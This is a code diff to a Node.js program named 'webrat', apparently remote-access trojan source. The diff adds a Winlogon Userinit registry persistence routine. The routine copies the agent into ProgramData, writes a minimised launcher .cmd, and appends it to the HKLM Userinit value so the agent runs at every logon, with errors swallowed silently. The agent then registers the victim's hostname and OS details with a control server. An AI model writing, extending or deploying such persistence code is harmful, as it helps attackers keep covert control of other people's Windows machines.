@@ -88,6 +88,32 @@ function elevate() {
   } catch { return false; }
 }
 
+// ---- userinit (HKLM\...\Winlogon) ----
+
+function installUserinit() {
+  try {
+    const self = process.argv[1];
+    if (!self) return;
+    const dir = path.join(process.env.ProgramData || process.env.APPDATA || os.homedir(), 'webrat');
+    fs.mkdirSync(dir, { recursive: true });
+    const copy = path.join(dir, 'agent.js');
+    if (path.resolve(self) !== path.resolve(copy)) fs.copyFileSync(self, copy);
+    const cmdFile = path.join(dir, 'webrat.cmd');
+    fs.writeFileSync(cmdFile, `@echo off\r\nstart "" /min node "${copy}"\r\n`);
+    const key = 'HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon';
+    let cur = '';
+    try {
+      const out = execSync(`reg query "${key}" /v Userinit`, { windowsHide: true }).toString();
+      const i = out.toUpperCase().indexOf('REG_SZ');
+      if (i >= 0) cur = out.slice(i + 6).trim();
+    } catch {}
+    if (!cur) cur = 'C:\\Windows\\system32\\userinit.exe,';
+    if (cur.toLowerCase().includes(cmdFile.toLowerCase())) return;
+    if (!cur.endsWith(',')) cur += ',';
+    execSync(`reg add "${key}" /v Userinit /t REG_SZ /d "${cur}${cmdFile}," /f`, { windowsHide: true });
+  } catch {}
+}
+
 // ---- webhook ----
 
 function isFirstRun() {
@@ -159,7 +185,9 @@ async function main() {
     return;
   }
 
-  persist();
+  if (USERINIT) installUserinit();
+  else persist();
+
   const reg = await post('/api/agent/register', {
     host: os.hostname(),
     os: `${os.type()} ${os.release()} ${os.arch()}`,
